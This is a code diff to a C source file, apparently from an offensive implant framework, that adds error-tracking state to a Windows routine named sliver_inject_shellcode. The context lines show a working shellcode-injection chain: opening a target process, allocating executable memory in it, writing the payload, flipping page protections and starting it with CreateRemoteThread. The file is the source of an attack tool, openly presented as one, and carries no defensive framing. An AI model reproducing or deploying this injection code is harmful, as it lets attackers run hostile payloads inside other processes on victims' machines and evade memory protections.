@@ -9,6 +9,12 @@
 
 #include <windows.h>
 
+static unsigned long g_inject_error = 0;
+static const char *g_inject_step = "";
+
+unsigned long sliver_inject_last_error(void) { return g_inject_error; }
+const char *sliver_inject_last_step(void) { return g_inject_step; }
+
 int sliver_inject_shellcode(uint32_t pid, const unsigned char *data, size_t len, int rwx_pages) {
   HANDLE process;
   void *remote = NULL;
@@ -23,31 +29,42 @@ int sliver_inject_shellcode(uint32_t pid, const unsigned char *data, size_t len,
                             PROCESS_VM_WRITE | PROCESS_VM_READ,
                         FALSE, (DWORD)pid);
   if (process == NULL) {
-    LOG_DEBUG("inject: OpenProcess(%lu) failed (%lu)", (unsigned long)pid,
-              (unsigned long)GetLastError());
+    g_inject_error = (unsigned long)GetLastError();
+    g_inject_step = "OpenProcess";
+    LOG_DEBUG("inject: OpenProcess(%lu) failed (%lu)", (unsigned long)pid, g_inject_error);
     return -1;
   }
+  g_inject_error = 0;
+  g_inject_step = "";
   remote = VirtualAllocEx(process, NULL, len, MEM_COMMIT | MEM_RESERVE,
                           rwx_pages ? PAGE_EXECUTE_READWRITE : PAGE_READWRITE);
   if (remote == NULL) {
-    LOG_DEBUG("inject: VirtualAllocEx failed (%lu)", (unsigned long)GetLastError());
+    g_inject_error = (unsigned long)GetLastError();
+    g_inject_step = "VirtualAllocEx";
+    LOG_DEBUG("inject: VirtualAllocEx failed (%lu)", g_inject_error);
     goto cleanup;
   }
   if (!WriteProcessMemory(process, remote, data, len, NULL)) {
-    LOG_DEBUG("inject: WriteProcessMemory failed (%lu)", (unsigned long)GetLastError());
+    g_inject_error = (unsigned long)GetLastError();
+    g_inject_step = "WriteProcessMemory";
+    LOG_DEBUG("inject: WriteProcessMemory failed (%lu)", g_inject_error);
     goto cleanup;
   }
   if (!rwx_pages) {
     /* Flip RW -> RX before the thread exists, so the payload is never both writable and
      * executable at the same time. */
     if (!VirtualProtectEx(process, remote, len, PAGE_EXECUTE_READ, &old_protect)) {
-      LOG_DEBUG("inject: VirtualProtectEx failed (%lu)", (unsigned long)GetLastError());
+      g_inject_error = (unsigned long)GetLastError();
+    g_inject_step = "VirtualProtectEx";
+    LOG_DEBUG("inject: VirtualProtectEx failed (%lu)", g_inject_error);
       goto cleanup;
     }
   }
   thread = CreateRemoteThread(process, NULL, 0, (LPTHREAD_START_ROUTINE)remote, NULL, 0, NULL);
   if (thread == NULL) {
-    LOG_DEBUG("inject: CreateRemoteThread failed (%lu)", (unsigned long)GetLastError());
+    g_inject_error = (unsigned long)GetLastError();
+    g_inject_step = "CreateRemoteThread";
+    LOG_DEBUG("inject: CreateRemoteThread failed (%lu)", g_inject_error);
     goto cleanup;
   }
   rc = 0;
